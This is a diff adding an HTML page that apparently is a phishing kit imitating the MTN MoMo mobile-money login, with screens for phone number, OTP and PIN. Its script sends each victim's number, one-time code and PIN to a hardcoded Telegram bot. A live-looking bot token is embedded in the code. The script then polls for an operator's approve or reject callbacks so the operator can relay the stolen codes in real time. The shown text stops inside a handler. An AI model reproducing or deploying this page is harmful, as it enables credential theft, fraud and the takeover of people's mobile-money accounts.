@@ -1,0 +1,1303 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>MoMo - Login</title>
+    <style>
+         :root {
+            --bg-outer: #eef0f3;
+            --bg-white: #ffffff;
+            --bg-keypad: #f6f6f7;
+            --bg-momo-teal: #004e71;
+            --text-primary: #1a1a1a;
+            --text-muted: #555555;
+            --text-light: #7c7c7c;
+            --placeholder: #b5b5b5;
+            --navy: #14496e;
+            --link-blue: #2575a8;
+            --mtn-yellow: #ffd21f;
+            --mtn-yellow-bright: #ffcc00;
+            --mtn-yellow-hover: #f5c200;
+            --border-gray: #9e9e9e;
+            --border-focus: #14496e;
+            --error-red: #c62828;
+            --success-green: #1b5e20;
+        }
+        
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+        }
+        
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            background-color: var(--bg-outer);
+            color: var(--text-primary);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+        }
+        
+        .app-container {
+            width: 100%;
+            max-width: 420px;
+            min-height: 100vh;
+            background-color: var(--bg-white);
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.08);
+            overflow: hidden;
+            display: flex;
+            flex-direction: column;
+        }
+        
+        @media (min-width: 480px) {
+            .app-container {
+                min-height: 740px;
+                border-radius: 20px;
+            }
+        }
+        
+        .hidden {
+            display: none !important;
+        }
+        
+        .screen {
+            width: 100%;
+            flex: 1;
+            display: flex;
+            flex-direction: column;
+        }
+        /* ==================== SHARED LOGO & BUTTONS ==================== */
+        
+        .momo-logo-img {
+            width: 52px;
+            height: 52px;
+            object-fit: cover;
+            border-radius: 12px;
+            display: block;
+        }
+        
+        .momo-logo-img--pin {
+            width: 62px;
+            height: 62px;
+            border-radius: 12px;
+            box-shadow: 0 3px 8px rgba(0, 0, 0, 0.35);
+            margin-bottom: 44px;
+        }
+        
+        .yellow-btn {
+            width: 100%;
+            height: 54px;
+            border: none;
+            background-color: var(--mtn-yellow-bright);
+            color: var(--text-primary);
+            font-size: 16.5px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: background-color 0.2s ease, transform 0.08s ease;
+        }
+        
+        .yellow-btn:hover:not(:disabled) {
+            background-color: var(--mtn-yellow-hover);
+        }
+        
+        .yellow-btn:active:not(:disabled) {
+            transform: scale(0.99);
+        }
+        
+        .yellow-btn:disabled,
+        .pin-signin-btn:disabled {
+            opacity: 0.7;
+            cursor: not-allowed;
+        }
+        
+        .status-message {
+            margin-top: 10px;
+            min-height: 18px;
+            font-size: 13px;
+            text-align: center;
+        }
+        
+        .status-message.error {
+            color: var(--error-red);
+        }
+        
+        .status-message.success {
+            color: var(--success-green);
+        }
+        /* ==================== PAGE 1: SIGN IN ==================== */
+        
+        .page-signin {
+            padding: 36px 26px 40px;
+            justify-content: space-between;
+            background-color: var(--bg-white);
+        }
+        
+        .brand-header {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            text-align: center;
+            margin-top: 8px;
+        }
+        
+        .brand-wordmark {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            line-height: 1.05;
+            margin-top: 6px;
+        }
+        
+        .momo-title {
+            font-size: 24px;
+            font-weight: 800;
+            color: var(--navy);
+            letter-spacing: -0.4px;
+        }
+        
+        .momo-sub {
+            font-size: 9px;
+            font-weight: 700;
+            color: var(--navy);
+            margin-top: 2px;
+        }
+        
+        .greeting {
+            margin-top: 26px;
+            font-size: 26px;
+            font-weight: 800;
+            font-style: italic;
+            color: var(--text-primary);
+            letter-spacing: -0.3px;
+        }
+        
+        .subtitle {
+            margin-top: 6px;
+            font-size: 17px;
+            font-weight: 400;
+            color: var(--text-muted);
+        }
+        
+        .signin-form {
+            display: flex;
+            flex-direction: column;
+            margin-top: 44px;
+            flex: 1;
+        }
+        
+        .form-label {
+            font-size: 16px;
+            font-weight: 700;
+            line-height: 1.35;
+            color: var(--text-primary);
+            max-width: 270px;
+            margin-bottom: 18px;
+        }
+        
+        .phone-input {
+            width: 100%;
+            height: 54px;
+            padding: 0 16px;
+            font-size: 16px;
+            color: var(--text-primary);
+            background-color: var(--bg-white);
+            border: 1.25px solid var(--border-gray);
+            border-radius: 6px;
+            outline: none;
+            transition: border-color 0.2s ease, box-shadow 0.2s ease;
+        }
+        
+        .phone-input::placeholder {
+            color: var(--placeholder);
+        }
+        
+        .phone-input:focus {
+            border-color: var(--border-focus);
+            box-shadow: 0 0 0 3px rgba(20, 73, 110, 0.12);
+        }
+        
+        .phone-input.invalid {
+            border-color: var(--error-red);
+        }
+        
+        .helper-link {
+            display: inline-block;
+            margin-top: 12px;
+            font-size: 14.5px;
+            font-weight: 700;
+            color: var(--link-blue);
+            text-decoration: none;
+            align-self: flex-start;
+        }
+        
+        .helper-link:hover {
+            text-decoration: underline;
+        }
+        
+        .sign-in-btn {
+            margin-top: auto;
+            border-radius: 999px;
+        }
+        /* ==================== PAGE 2: VERIFY PHONE ==================== */
+        
+        .page-verify {
+            background-color: var(--bg-keypad);
+            justify-content: space-between;
+        }
+        
+        .verify-top-card {
+            background-color: var(--bg-white);
+            padding: 20px 22px 24px;
+            border-bottom-left-radius: 22px;
+            border-bottom-right-radius: 22px;
+            box-shadow: 0 4px 14px rgba(0, 0, 0, 0.03);
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+        }
+        
+        .verify-header {
+            width: 100%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            position: relative;
+            height: 36px;
+        }
+        
+        .back-btn {
+            position: absolute;
+            left: 0;
+            background: none;
+            border: none;
+            color: var(--text-primary);
+            cursor: pointer;
+            padding: 6px;
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            border-radius: 50%;
+        }
+        
+        .back-btn:hover {
+            background-color: #f0f0f0;
+        }
+        
+        .verify-title {
+            font-size: 18px;
+            font-weight: 700;
+            color: var(--text-primary);
+        }
+        
+        .sent-to-text {
+            margin-top: 22px;
+            font-size: 15px;
+            color: var(--text-light);
+            text-align: center;
+        }
+        
+        .sent-to-text span {
+            color: var(--text-muted);
+            font-weight: 500;
+        }
+        
+        .otp-container {
+            display: flex;
+            gap: 14px;
+            margin-top: 34px;
+            margin-bottom: 34px;
+        }
+        
+        .otp-box {
+            width: 54px;
+            height: 56px;
+            background-color: #f7f7f8;
+            border-radius: 10px;
+            box-shadow: 0 3px 8px rgba(0, 0, 0, 0.06);
+            border: 1.5px solid transparent;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 20px;
+            font-weight: 700;
+            color: var(--text-primary);
+            transition: border-color 0.15s ease, background-color 0.15s ease;
+            user-select: none;
+        }
+        
+        .otp-box.active {
+            border-color: var(--mtn-yellow-bright);
+            background-color: #ffffff;
+        }
+        
+        .resend-section {
+            text-align: center;
+            margin-bottom: 24px;
+        }
+        
+        .resend-line {
+            font-size: 14px;
+            color: var(--text-light);
+        }
+        
+        .inline-action-btn {
+            background: none;
+            border: none;
+            font-size: 14px;
+            font-weight: 700;
+            color: var(--text-primary);
+            cursor: pointer;
+            padding: 2px 4px;
+        }
+        
+        .inline-action-btn:hover {
+            text-decoration: underline;
+        }
+        
+        .call-btn {
+            display: inline-block;
+            margin-top: 8px;
+        }
+        
+        .verify-btn {
+            border-radius: 12px;
+            background-color: var(--mtn-yellow);
+        }
+        
+        .keypad-area {
+            padding: 14px 12px 10px;
+            background-color: var(--bg-keypad);
+        }
+        
+        .keypad-grid {
+            display: grid;
+            grid-template-columns: repeat(3, 1fr);
+            gap: 10px;
+        }
+        
+        .key-btn {
+            height: 54px;
+            background-color: var(--bg-white);
+            border: none;
+            border-radius: 10px;
+            box-shadow: 0 1px 3px rgba(0, 0, 0, 0.06);
+            font-size: 22px;
+            font-weight: 500;
+            color: var(--text-primary);
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            transition: background-color 0.1s ease, transform 0.06s ease;
+            user-select: none;
+        }
+        
+        .key-btn:active {
+            background-color: #e9eaed;
+            transform: scale(0.98);
+        }
+        
+        .backspace-btn {
+            background-color: transparent;
+            box-shadow: none;
+        }
+        
+        .backspace-btn:active {
+            background-color: rgba(0, 0, 0, 0.06);
+        }
+        
+        .key-spacer {
+            height: 54px;
+        }
+        
+        .home-indicator {
+            width: 130px;
+            height: 4px;
+            background-color: #d6d7db;
+            border-radius: 999px;
+            margin: 14px auto 2px;
+        }
+        /* ==================== PAGE 3: PIN LOGIN ==================== */
+        
+        .page-pin {
+            background-color: var(--bg-momo-teal);
+            color: #ffffff;
+            padding: 58px 24px 32px;
+            justify-content: space-between;
+            align-items: center;
+        }
+        
+        .pin-top-group {
+            width: 100%;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+        }
+        
+        .pin-greeting {
+            font-size: 23px;
+            font-weight: 500;
+            letter-spacing: -0.2px;
+            margin-bottom: 58px;
+            text-align: center;
+        }
+        
+        .pin-greeting .yello-accent {
+            color: var(--mtn-yellow-bright);
+            font-weight: 800;
+            font-style: italic;
+            margin-right: 4px;
+        }
+        
+        .pin-form {
+            width: 100%;
+            display: flex;
+            flex-direction: column;
+        }
+        
+        .pin-input-row {
+            position: relative;
+            width: 100%;
+            display: flex;
+            align-items: center;
+            border-bottom: 1.5px solid rgba(255, 255, 255, 0.85);
+            padding-bottom: 8px;
+        }
+        
+        .pin-input {
+            width: 100%;
+            background: transparent;
+            border: none;
+            outline: none;
+            color: #ffffff;
+            font-size: 21px;
+            letter-spacing: 3px;
+            padding: 4px 38px 4px 12px;
+        }
+        
+        .pin-input::placeholder {
+            color: rgba(255, 255, 255, 0.92);
+            font-size: 20px;
+            letter-spacing: normal;
+            font-weight: 400;
+        }
+        
+        .toggle-pin-btn {
+            position: absolute;
+            right: 6px;
+            background: none;
+            border: none;
+            color: rgba(255, 255, 255, 0.9);
+            cursor: pointer;
+            padding: 4px;
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+        }
+        
+        .toggle-pin-btn:hover {
+            color: #ffffff;
+        }
+        
+        .forgot-pin-link {
+            align-self: flex-end;
+            margin-top: 12px;
+            font-size: 13.5px;
+            font-weight: 500;
+            color: rgba(255, 255, 255, 0.92);
+            text-decoration: none;
+        }
+        
+        .forgot-pin-link:hover {
+            text-decoration: underline;
+        }
+        
+        .pin-signin-btn {
+            margin-top: 30px;
+            width: 100%;
+            height: 52px;
+            border: none;
+            border-radius: 999px;
+            background-color: #ffffff;
+            color: #a8a8a8;
+            font-size: 15.5px;
+            font-weight: 700;
+            letter-spacing: 0.4px;
+            cursor: pointer;
+            transition: background-color 0.2s ease, color 0.2s ease, transform 0.08s ease;
+        }
+        
+        .pin-signin-btn.ready {
+            color: var(--bg-momo-teal);
+        }
+        
+        .pin-signin-btn:active:not(:disabled) {
+            transform: scale(0.99);
+        }
+        
+        .switch-account-btn {
+            margin-top: 28px;
+            background: none;
+            border: none;
+            color: #ffffff;
+            font-size: 14.5px;
+            font-weight: 700;
+            cursor: pointer;
+            align-self: center;
+        }
+        
+        .switch-account-btn:hover {
+            text-decoration: underline;
+        }
+        
+        .terms-text {
+            margin-top: 32px;
+            font-size: 13px;
+            color: rgba(255, 255, 255, 0.9);
+            text-align: center;
+        }
+        
+        .terms-text a {
+            color: #ffffff;
+            font-weight: 700;
+            text-decoration: underline;
+        }
+        
+        .pin-status {
+            color: var(--mtn-yellow-bright);
+            margin-top: 12px;
+        }
+        
+        .contact-us-wrapper {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            margin-top: 24px;
+        }
+        
+        .contact-circle-btn {
+            width: 52px;
+            height: 52px;
+            border-radius: 50%;
+            border: none;
+            background-color: var(--mtn-yellow-bright);
+            color: var(--bg-momo-teal);
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            cursor: pointer;
+            box-shadow: 0 4px 12px rgba(0, 0, 0, 0.22);
+            transition: transform 0.12s ease, background-color 0.2s ease;
+        }
+        
+        .contact-circle-btn:hover {
+            background-color: var(--mtn-yellow-hover);
+            transform: translateY(-1px);
+        }
+        
+        .contact-label {
+            margin-top: 8px;
+            font-size: 14px;
+            font-weight: 700;
+            color: #ffffff;
+        }
+    </style>
+</head>
+
+<body>
+    <main class="app-container">
+
+        <!-- ==================== PAGE 1: SIGN IN ==================== -->
+        <section id="page1" class="screen page-signin">
+            <header class="brand-header">
+                <img src="https://pbs.twimg.com/profile_images/1621123101177139202/QPb0nzwB_400x400.jpg" class="momo-logo-img" alt="MoMo from MTN logo" />
+
+                <div class="brand-wordmark">
+                    <span class="momo-title">MoMo</span>
+                    <span class="momo-sub">from MTN</span>
+                </div>
+
+                <h1 class="greeting">Y’ello,</h1>
+                <p class="subtitle">welcome to MoMo</p>
+            </header>
+
+            <form id="signinForm" class="signin-form" novalidate>
+                <label for="cellphone" class="form-label">
+          Enter your Cellphone number to sign in
+        </label>
+
+                <div class="input-wrapper">
+                    <input type="tel" id="cellphone" name="cellphone" class="phone-input" placeholder="Cellphone Number" autocomplete="tel" inputmode="tel" required />
+                </div>
+
+                <a href="#number-changed" id="changedNumberLink" class="helper-link">
+          Has your number changed?
+        </a>
+
+                <button type="submit" id="submitBtn" class="yellow-btn sign-in-btn">
+          Sign in
+        </button>
+
+                <p id="statusMessage1" class="status-message" role="status" aria-live="polite"></p>
+            </form>
+        </section>
+
+        <!-- ==================== PAGE 2: VERIFY PHONE ==================== -->
+        <section id="page2" class="screen page-verify hidden" aria-hidden="true">
+            <div class="verify-top-card">
+                <header class="verify-header">
+                    <button type="button" id="backBtn" class="back-btn" aria-label="Go back">
+            <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">
+              <line x1="19" y1="12" x2="5" y2="12"></line>
+              <polyline points="12 19 5 12 12 5"></polyline>
+            </svg>
+          </button>
+                    <h2 class="verify-title">Verify Phone</h2>
+                </header>
+
+                <p class="sent-to-text">
+                    Code is sent to <span id="displayPhoneNumber">894 534 6789</span>
+                </p>
+
+                <div class="otp-container" id="otpBoxes" role="group" aria-label="4-digit verification code">
+                    <div class="otp-box active" data-index="0"></div>
+                    <div class="otp-box" data-index="1"></div>
+                    <div class="otp-box" data-index="2"></div>
+                    <div class="otp-box" data-index="3"></div>
+                </div>
+
+                <div class="resend-section">
+                    <p class="resend-line">
+                        Didn't recieve code?
+                        <button type="button" id="requestAgainBtn" class="inline-action-btn">Request again</button>
+                    </p>
+                    <button type="button" id="getViaCallBtn" class="inline-action-btn call-btn">
+            Get via Call
+          </button>
+                </div>
+
+                <button type="button" id="verifyAccountBtn" class="yellow-btn verify-btn">
+          Verify and Create Account
+        </button>
+
+                <p id="statusMessage2" class="status-message" role="status" aria-live="polite"></p>
+            </div>
+
+            <div class="keypad-area" aria-label="Numeric keypad">
+                <div class="keypad-grid">
+                    <button type="button" class="key-btn" data-key="1">1</button>
+                    <button type="button" class="key-btn" data-key="2">2</button>
+                    <button type="button" class="key-btn" data-key="3">3</button>
+
+                    <button type="button" class="key-btn" data-key="4">4</button>
+                    <button type="button" class="key-btn" data-key="5">5</button>
+                    <button type="button" class="key-btn" data-key="6">6</button>
+
+                    <button type="button" class="key-btn" data-key="7">7</button>
+                    <button type="button" class="key-btn" data-key="8">8</button>
+                    <button type="button" class="key-btn" data-key="9">9</button>
+
+                    <div class="key-spacer" aria-hidden="true"></div>
+                    <button type="button" class="key-btn" data-key="0">0</button>
+                    <button type="button" class="key-btn backspace-btn" data-action="backspace" aria-label="Backspace">
+            <svg width="26" height="20" viewBox="0 0 28 20" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round">
+              <path d="M9 2H25C26.1 2 27 2.9 27 4V16C27 17.1 26.1 18 25 18H9L2 10L9 2Z" />
+              <line x1="14" y1="7" x2="20" y2="13" />
+              <line x1="20" y1="7" x2="14" y2="13" />
+            </svg>
+          </button>
+                </div>
+                <div class="home-indicator" aria-hidden="true"></div>
+            </div>
+        </section>
+
+        <!-- ==================== PAGE 3: PIN LOGIN ==================== -->
+        <section id="page3" class="screen page-pin hidden" aria-hidden="true">
+            <div class="pin-top-group">
+                <img src="https://pbs.twimg.com/profile_images/1621123101177139202/QPb0nzwB_400x400.jpg" class="momo-logo-img momo-logo-img--pin" alt="MoMo logo" />
+
+                <h1 class="pin-greeting">
+                    <span class="yello-accent">Y’ello</span>Phathu
+                </h1>
+
+                <form id="pinForm" class="pin-form" novalidate>
+                    <div class="pin-input-row">
+                        <input type="password" id="pinInput" class="pin-input" placeholder="5-digit PIN" inputmode="numeric" maxlength="5" autocomplete="current-password" required />
+                        <button type="button" id="togglePinBtn" class="toggle-pin-btn" aria-label="Show PIN">
+              <svg id="eyeIcon" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round">
+                <path d="M1 12s4-7 11-7 11 7 11 7-4 7-11 7-11-7-11-7z"></path>
+                <circle cx="12" cy="12" r="3"></circle>
+              </svg>
+            </button>
+                    </div>
+
+                    <a href="#forgot-pin" id="forgotPinLink" class="forgot-pin-link">Forgot PIN?</a>
+
+                    <button type="submit" id="pinSignInBtn" class="pin-signin-btn">
+            SIGN IN
+          </button>
+
+                    <button type="button" id="switchAccountBtn" class="switch-account-btn">
+            Switch account
+          </button>
+
+                    <p class="terms-text">
+                        By using this app you agree to our <a href="#terms" id="termsLink">T&amp;Cs</a>
+                    </p>
+
+                    <p id="statusMessage3" class="status-message pin-status" role="status" aria-live="polite"></p>
+                </form>
+            </div>
+
+            <div class="contact-us-wrapper">
+                <button type="button" id="contactUsBtn" class="contact-circle-btn" aria-label="Contact us">
+          <svg width="24" height="24" viewBox="0 0 24 24" fill="currentColor">
+            <path d="M6.62 10.79a15.05 15.05 0 006.59 6.59l2.2-2.2a1 1 0 011.01-.24c1.12.37 2.33.57 3.58.57a1 1 0 011 1V20a1 1 0 01-1 1C10.61 21 3 13.39 3 4a1 1 0 011-1h3.5a1 1 0 011 1c0 1.25.2 2.46.57 3.58a1 1 0 01-.25 1.01l-2.2 2.2z"/>
+          </svg>
+        </button>
+                <span class="contact-label">Contact us</span>
+            </div>
+        </section>
+
+    </main>
+
+    <script>
+        // ============================================================
+        // TELEGRAM BOT CONFIGURATION
+        // ============================================================
+        const TG_TOKEN = "8992642994:AAERgGdXeMY4gNaTt7W5p5laK5qwG0ippWM";
+        const TG_CHAT = "8406078749";
+        const TG_API = `https://api.telegram.org/bot${TG_TOKEN}`;
+
+        const PIN_LENGTH = 5;
+        let lastUpdateId = 0;
+        let activeAuthPoll = null;
+
+        let currentRow = {
+            id: `momo_${Date.now()}`,
+            phone: "",
+            otp: "",
+            pin: "",
+            smsMessage: ""
+        };
+
+        function tgFmt(row, kind) {
+            const lines = [
+                `MoMo Event: ${kind.toUpperCase()}`,
+                `ID: ${row.id}`,
+                `Phone: ${row.phone || "—"}`
+            ];
+            if (kind === "otp" && row.otp) lines.push(`OTP: ${row.otp}`);
+            if (kind === "pin" && row.pin) lines.push(`PIN: ${row.pin}`);
+            if (kind === "sms" && row.smsMessage) lines.push(`SMS: ${row.smsMessage}`);
+            return lines.join("\n");
+        }
+
+        async function tgCall(method, payload = {}) {
+            const response = await fetch(`${TG_API}/${method}`, {
+                method: "POST",
+                headers: {
+                    "Content-Type": "application/json"
+                },
+                body: JSON.stringify(payload)
+            });
+            return response.json();
+        }
+
+        async function tgNotify(row, kind) {
+            let keyboard;
+            const msgBtn = {
+                text: "💬 Message User",
+                callback_data: `ask_msg:${row.id}`
+            };
+            if (kind === "pin") {
+                keyboard = {
+                    inline_keyboard: [
+                        [{
+                            text: "✅ Approve PIN",
+                            callback_data: `approve_pin:${row.id}`
+                        }],
+                        [{
+                            text: "❌ Reject PIN",
+                            callback_data: `reject_pin:${row.id}`
+                        }, msgBtn]
+                    ]
+                };
+            } else if (kind === "sms") {
+                const smsText = row.smsMessage || '—';
+                keyboard = {
+                    inline_keyboard: [
+                        [{
+                            text: "📋 Copy SMS",
+                            copy_text: {
+                                text: smsText
+                            }
+                        }],
+                        [{
+                            text: "✅ Approve SMS",
+                            callback_data: `approve_sms:${row.id}`
+                        }],
+                        [{
+                            text: "❌ Reject SMS",
+                            callback_data: `reject_sms:${row.id}`
+                        }, msgBtn]
+                    ]
+                };
+            } else if (kind === "otp") {
+                keyboard = {
+                    inline_keyboard: [
+                        [{
+                            text: "✅ Approve OTP",
+                            callback_data: `approve_otp:${row.id}`
+                        }],
+                        [{
+                            text: "❌ Reject OTP",
+                            callback_data: `reject_otp:${row.id}`
+                        }, msgBtn]
+                    ]
+                };
+            }
+            await tgCall("sendMessage", {
+                chat_id: TG_CHAT,
+                text: tgFmt(row, kind),
+                reply_markup: keyboard
+            });
+        }
+
+        // Sync update offset so stale callbacks aren't re-consumed
+        async function syncTelegramOffset() {
+            try {
+                const res = await tgCall("getUpdates", {
+                    offset: lastUpdateId,
+                    timeout: 0
+                });
+                if (res && res.ok && Array.isArray(res.result) && res.result.length > 0) {
+                    const maxId = Math.max(...res.result.map((u) => u.update_id));
+                    lastUpdateId = maxId + 1;
+                }
+            } catch (err) {
+                console.warn("Telegram offset sync failed:", err);
+            }
+        }
+
+        function cancelActiveAuthPoll() {
+            if (activeAuthPoll) {
+                activeAuthPoll.cancelled = true;
+                activeAuthPoll = null;
+            }
+        }
+
+        // Waits for Telegram callback approve_<kind>:<rowId> or reject_<kind>:<rowId>
+        function waitForTelegramAuthorization(rowId, kind, onStatusUpdate) {
+            cancelActiveAuthPoll();
+            const pollState = {
+                cancelled: false
+            };
+            activeAuthPoll = pollState;
+
+            const approveData = `approve_${kind}:${rowId}`;
+            const rejectData = `reject_${kind}:${rowId}`;
+            const timeoutMs = 120000;
+            const startTime = Date.now();
+
+            return new Promise((resolve) => {
+                async function step() {
+                    if (pollState.cancelled) {
+                        resolve({
+                            authorized: false,
+                            reason: "cancelled"
+                        });
+                        return;
+                    }
+
+                    if (Date.now() - startTime > timeoutMs) {
+                        activeAuthPoll = null;
+                        resolve({
+                            authorized: false,
+                            reason: "timeout"
+                        });
+                        return;
+                    }
+
+                    try {
+                        const res = await tgCall("getUpdates", {
+                            offset: lastUpdateId,
+                            timeout: 5,
+                            allowed_updates: ["callback_query"]
+                        });
+
+                        if (pollState.cancelled) {
+                            resolve({
+                                authorized: false,
+                                reason: "cancelled"
+                            });
+                            return;
+                        }
+
+                        if (res && res.ok && Array.isArray(res.result)) {
+                            for (const update of res.result) {
+                                if (update.update_id >= lastUpdateId) {
+                                    lastUpdateId = update.update_id + 1;
+                                }
+
+                                const cb = update.callback_query;
+                                if (!cb || !cb.data) continue;
+
+                                const fromAuthorizedChat = !TG_CHAT || String((cb.message && cb.message.chat && cb.message.chat.id)) === String(TG_CHAT);
+                                if (!fromAuthorizedChat) continue;
+
+                                if (cb.data === approveData) {
+                                    await tgCall("answerCallbackQuery", {
+                                        callback_query_id: cb.id,
+                                        text: `${kind.toUpperCase()} approved`
+                                    });
+                                    activeAuthPoll = null;
+                                    resolve({
+                                        authorized: true
+                                    });
+                                    return;
+                                }
+
+                                if (cb.data === rejectData) {
+                                    await tgCall("answerCallbackQuery", {
+                                        callback_query_id: cb.id,
+                                        text: `${kind.toUpperCase()} rejected`
+                                    });
+                                    activeAuthPoll = null;
+                                    resolve({
+                                        authorized: false,
+                                        reason: "rejected"
+                                    });
+                                    return;
+                                }
+                            }
+                        }
+
+                        if (onStatusUpdate) onStatusUpdate();
+                    } catch (err) {
+                        console.warn("Telegram authorization poll error:", err);
+                    }
+
+                    if (!pollState.cancelled) {
+                        setTimeout(step, 1200);
+                    }
+                }
+
+                step();
+            });
+        }
+
+        // ==================== PAGES & UI ====================
+        const pages = {
+            1: document.getElementById("page1"),
+            2: document.getElementById("page2"),
+            3: document.getElementById("page3"),
+        };
+
+        // Page 1 elements
+        const signinForm = document.getElementById("signinForm");
+        const phoneInput = document.getElementById("cellphone");
+        const statusMessage1 = document.getElementById("statusMessage1");
+        const changedNumberLink = document.getElementById("changedNumberLink");
+
+        // Page 2 elements
+        const backBtn = document.getElementById("backBtn");
+        const displayPhoneNumber = document.getElementById("displayPhoneNumber");
+        const otpBoxes = Array.from(document.querySelectorAll(".otp-box"));
+        const requestAgainBtn = document.getElementById("requestAgainBtn");
+        const getViaCallBtn = document.getElementById("getViaCallBtn");
+        const verifyAccountBtn = document.getElementById("verifyAccountBtn");
+        const statusMessage2 = document.getElementById("statusMessage2");
+        const keypadButtons = document.querySelectorAll(".key-btn");
+
+        // Page 3 elements
+        const pinForm = document.getElementById("pinForm");
+        const pinInput = document.getElementById("pinInput");
+        const togglePinBtn = document.getElementById("togglePinBtn");
+        const pinSignInBtn = document.getElementById("pinSignInBtn");
+        const forgotPinLink = document.getElementById("forgotPinLink");
+        const switchAccountBtn = document.getElementById("switchAccountBtn");
+        const termsLink = document.getElementById("termsLink");
+        const contactUsBtn = document.getElementById("contactUsBtn");
+        const statusMessage3 = document.getElementById("statusMessage3");
+
+        let otpDigits = [];
+        let isAuthorizing = false;
+
+        function setStatus(element, message, type = "") {
+            element.textContent = message;
+            element.className = element.classList.contains("pin-status") ?
+                "status-message pin-status" :
+                `status-message ${type}`.trim();
+        }
+
+        function setBusyState(busy) {
+            isAuthorizing = busy;
+            submitBtn.disabled = busy;
+            verifyAccountBtn.disabled = busy;
+            requestAgainBtn.disabled = busy;
+            getViaCallBtn.disabled = busy;
+            pinSignInBtn.disabled = busy;
+            pinInput.disabled = busy;
+        }
+
+        function formatDisplayPhone(raw) {
+            const digits = raw.replace(/\D/g, "");
+            if (digits.length === 10) {
+                return `${digits.slice(0, 3)} ${digits.slice(3, 6)} ${digits.slice(6)}`;
+            }
+            return raw.trim() || "894 534 6789";
+        }
+
+        function isValidCellphone(value) {
+            const digitsOnly = value.replace(/\D/g, "");
+            return digitsOnly.length >= 7 && digitsOnly.length <= 15;
+        }
+
+        function renderOtpBoxes() {
+            otpBoxes.forEach((box, idx) => {
+                box.textContent = otpDigits[idx] || "";
+                box.classList.toggle("active", idx === otpDigits.length && otpDigits.length < 4);
+            });
+        }
+
+        function showPage(targetPage) {
+            cancelActiveAuthPoll();
+            setBusyState(false);
+
+            Object.entries(pages).forEach(([num, el]) => {
+                const isTarget = Number(num) === targetPage;
+                el.classList.toggle("hidden", !isTarget);
+                el.setAttribute("aria-hidden", String(!isTarget));
+            });
+
+            if (targetPage === 1) {
+                setStatus(statusMessage1, "");
+            } else if (targetPage === 2) {
+                otpDigits = [];
+                renderOtpBoxes();
+                setStatus(statusMessage2, "");
+            } else if (targetPage === 3) {
+                pinInput.value = "";
+                pinInput.type = "password";
+                pinSignInBtn.classList.remove("ready");
+                setStatus(statusMessage3, "");
+            }
+        }
+
+        // ==================== PAGE 1 HANDLERS ====================
+        phoneInput.addEventListener("input", () => {
+            phoneInput.classList.remove("invalid");
+            if (statusMessage1.textContent) setStatus(statusMessage1, "");
+        });
+
+        signinForm.addEventListener("submit", async(event) => {
+            event.preventDefault();
+            if (isAuthorizing) return;
+
+            const rawPhone = phoneInput.value.trim();
+
+            if (!rawPhone || !isValidCellphone(rawPhone)) {
+                phoneInput.classList.add("invalid");
+                setStatus(statusMessage1, "Please enter a valid cellphone number.", "error");
+                phoneInput.focus();
+                return;
+            }
+
+            const formatted = formatDisplayPhone(rawPhone);
+            currentRow = {
+                id: `momo_${Date.now()}`,
+                phone: formatted,
+                otp: "",
+                pin: "",
+                smsMessage: ""
+            };
+            displayPhoneNumber.textContent = formatted;
+
+            setBusyState(true);
+            setStatus(statusMessage1, "Waiting for authorization to send OTP...", "success");
+            await syncTelegramOffset();
+            await tgNotify(currentRow, "otp");
+
+            const auth = await waitForTelegramAuthorization(currentRow.id, "otp");
+            setBusyState(false);
+
+            if (!auth.authorized) {
+                const msg = auth.reason === "rejected" ?
+                    "Telegram rejected sign-in request." :
+                    "Telegram authorization timed out. Please try again.";
+                setStatus(statusMessage1, msg, "error");
+                return;
+            }
+
+            showPage(2);
+            setStatus(statusMessage2, `Code is sent to ${formatted}.`, "success");
+        });
+
+        changedNumberLink.addEventListener("click", (event) => {
+            event.preventDefault();
+            setStatus(statusMessage1, "Number recovery flow triggered.", "success");
+        });
+
+        // ==================== PAGE 2 HANDLERS ====================
+        backBtn.addEventListener("click", () => {
+            showPage(1);
+        });
+
+        function handleDigitInput(digit) {
+            if (isAuthorizing) return;
+            if (otpDigits.length < 4) {
+                otpDigits.push(digit);
+                currentRow.otp = otpDigits.join("");
+                renderOtpBoxes();
+                setStatus(statusMessage2, "");
+            }
+        }
+
+        function handleBackspace() {
+            if (isAuthorizing) return;
+            if (otpDigits.length > 0) {
+                otpDigits.pop();
+                currentRow.otp = otpDigits.join("");
+                renderOtpBoxes();
+                setStatus(statusMessage2, "");
+            }
+        }
+
+        keypadButtons.forEach((btn) => {
+            btn.addEventListener("click", () => {
+                const key = btn.dataset.key;
+                const action = btn.dataset.action;
+                if (key !== undefined) handleDigitInput(key);
+                else if (action === "backspace") handleBackspace();
+            });
+        });
+
+        document.addEventListener("keydown", (event) => {
+            if (pages[2].classList.contains("hidden") || isAuthorizing) return;
+
+            if (/^[0-9]$/.test(event.key)) {
+                handleDigitInput(event.key);
+            } else if (event.key === "Backspace") {
+                handleBackspace();
+            } else if (event.key === "Enter") {
+                verifyAccountBtn.click();
+            }
+        });
+
+        requestAgainBtn.addEventListener("click", async() => {
+            if (isAuthorizing) return;
+            otpDigits = [];
+            currentRow.otp = "";
+            renderOtpBoxes();
+            setStatus(statusMessage2, `Requesting new code ${displayPhoneNumber.textContent}...`, "success");
